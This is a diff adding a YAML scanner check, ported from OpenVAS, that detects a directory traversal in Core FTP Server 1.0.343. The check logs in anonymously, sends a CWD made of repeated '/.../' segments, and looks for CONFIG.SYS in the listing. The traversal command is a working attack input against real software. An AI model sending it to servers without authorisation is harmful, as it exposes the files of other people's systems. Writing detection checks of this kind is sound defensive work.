@@ -1,0 +1,210 @@
+# Core FTP Server 1.0.343 directory traversal (no CVE)
+#
+# Core FTP Server treats a CWD to "/.../" segments as a climb out of the FTP root: after CWD
+# /.../.../.../.../.../.../.../.../.../.../.../.../.../.../.../... the session sits at the drive root and
+# LIST shows its files (CONFIG.SYS on a Windows system drive).
+#
+# Detection (QoD 75, read-only): on an FTP server whose greeting names "Core FTP", log in as anonymous, then
+#   1. control: LIST in the home directory must not show CONFIG.SYS (a server rooted at the system drive
+#      shows it anyway and is not reported);
+#   2. CWD /.../ x15 must answer "250 CWD command successful", then LIST over a passive data connection
+#      must show CONFIG.SYS.
+# Only PASV, CWD, LIST and QUIT are sent; the listing is never recorded, only a marker.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/gb_core_ftp_server_40422.nasl (GPL-2.0-only);
+# improvement: the home-directory LIST control.
+uid: 5d19c4e8-2a63-4f07-b8d1-0c7e93a6f2b4
+name: "Core FTP Server directory traversal lists the system drive"
+description: |
+  Core FTP Server 1.0.343 lets a logged-in user leave the FTP root: after a CWD made of "/.../"
+  segments the LIST command returns the files of the Windows system drive.
+
+  On a server whose greeting names Core FTP, this check logs in as anonymous, lists the home
+  directory (it must not show CONFIG.SYS), then changes directory with "/.../" segments, requires
+  the "250 CWD command successful" reply and lists again over a passive data connection, requiring
+  CONFIG.SYS in the listing. Nothing is read or written besides the directory listings.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [core-ftp, ftp, directory-traversal, windows]
+services: [ftp]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-acc
+    action: set_var
+    var_name: acc
+    var_value: {plain: false, trav: false}
+
+  - id: open
+    action: tcp_open
+    handle: ftp
+    port: "{{port}}"
+    read_banner: true
+    timeout_secs: 10
+    store_as: ftpo
+
+  - id: login
+    action: tcp_send
+    condition: 'ftpo.connected == true && type_of(ftpo.banner) == "string" && stridx(ftpo.banner, "Core FTP") >= 0'
+    handle: ftp
+    send: "USER anonymous\r\n"
+    timeout_secs: 5
+    store_as: user_r
+
+  - id: pass
+    action: tcp_send
+    condition: 'type_of(user_r.response) == "string" && ereg("^(331|230)", user_r.response)'
+    handle: ftp
+    send: "PASS noctis@example.org\r\n"
+    timeout_secs: 5
+    store_as: pass_r
+
+  - id: init-phase
+    action: set_var
+    var_name: ph_ok
+    var_value: false
+    loop:
+      over: ["plain", "trav"]
+      var: ph
+
+  - id: init-cwd
+    action: set_var
+    var_name: cwd_r
+    var_value: {response: ""}
+
+  - id: init-pasv
+    action: set_var
+    var_name: pasv_r
+    var_value: {response: ""}
+
+  - id: init-dopen
+    action: set_var
+    var_name: dopen
+    var_value: {connected: false}
+
+  - id: init-retr
+    action: set_var
+    var_name: retr_r
+    var_value: {response: ""}
+
+  - id: init-dat
+    action: set_var
+    var_name: dat_r
+    var_value: {response: ""}
+
+  - id: init-fin
+    action: set_var
+    var_name: fin_r
+    var_value: {response: ""}
+
+  - id: cwd
+    action: tcp_send
+    condition: 'ph == "trav" && type_of(pass_r.response) == "string" && ereg("^230", pass_r.response)'
+    handle: ftp
+    send: "CWD /.../.../.../.../.../.../.../.../.../.../.../.../.../.../.../...\r\n"
+    timeout_secs: 5
+    store_as: cwd_r
+
+  - id: pasv
+    action: tcp_send
+    condition: 'type_of(pass_r.response) == "string" && ereg("^230", pass_r.response)'
+    handle: ftp
+    send: "PASV\r\n"
+    timeout_secs: 5
+    store_as: pasv_r
+
+  - id: port
+    action: script
+    store_as: dport
+    code: |
+      let t = if type_of(pasv_r.response) == "string" { pasv_r.response } else { "" };
+      let p = 0;
+      let m = eregmatch("(?m)^227 [^\r\n]*?\\d+,\\d+,\\d+,\\d+,(\\d+),(\\d+)", t);
+      if m.len() > 2 { p = int(m[1]) * 256 + int(m[2]); }
+      if p <= 0 || p >= 65536 { p = 0; }
+      p
+
+  - id: dopen
+    action: tcp_open
+    condition: "dport > 0"
+    handle: data
+    port: "{{dport}}"
+    timeout_secs: 10
+    store_as: dopen
+
+  - id: list
+    action: tcp_send
+    condition: "dopen.connected == true"
+    handle: ftp
+    send: "LIST\r\n"
+    timeout_secs: 5
+    store_as: retr_r
+
+  - id: dat
+    action: tcp_send
+    condition: "dopen.connected == true"
+    handle: data
+    send: ""
+    timeout_secs: 3
+    store_as: dat_r
+
+  - id: dclose
+    action: tcp_close
+    handle: data
+
+  - id: fin
+    action: tcp_send
+    condition: 'dopen.connected == true && type_of(retr_r.response) == "string" && ereg("^1[0-9][0-9]", retr_r.response) && !ereg("(^|\\n)[2-5][0-9][0-9][ -]", retr_r.response)'
+    handle: ftp
+    send: ""
+    timeout_secs: 3
+    store_as: fin_r
+
+  - id: res
+    action: script
+    store_as: acc
+    code: |
+      let d = if type_of(dat_r.response) == "string" { dat_r.response } else { "" };
+      let listed = ereg("CONFIG\\.SYS", d);
+      let a = acc;
+      if ph == "plain" { a.plain = listed; }
+      if ph == "trav" { a.trav = listed; }
+      a
+
+  - id: verdict
+    action: script
+    condition: 'ph == "trav"'
+    store_as: v
+    code: |
+      #{ ok: acc.plain == false && acc.trav == true && type_of(cwd_r.response) == "string" && stridx(cwd_r.response, "250 CWD command successful") >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: 'ph == "trav" && v.ok'
+    on_match:
+      finding:
+        title: "Core FTP Server directory traversal"
+        description: "After CWD /.../.../ (repeated), LIST returned a directory listing containing CONFIG.SYS, while the same LIST in the home directory did not: the server lets a session leave its FTP root."
+        remediation: "Update Core FTP Server to a release newer than 1.0.343 that rejects directory names made of dots, and restrict FTP access to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "Core FTP Server: CWD with /.../ segments then LIST listed CONFIG.SYS; the LIST in the home directory did not"
+      stop: true
+
+  - id: quit
+    action: tcp_send
+    condition: 'ph == "trav" && ftpo.connected == true'
+    handle: ftp
+    send: "QUIT\r\n"
+    timeout_secs: 3
+
+  - id: close
+    action: tcp_close
+    condition: 'ph == "trav"'
+    handle: ftp
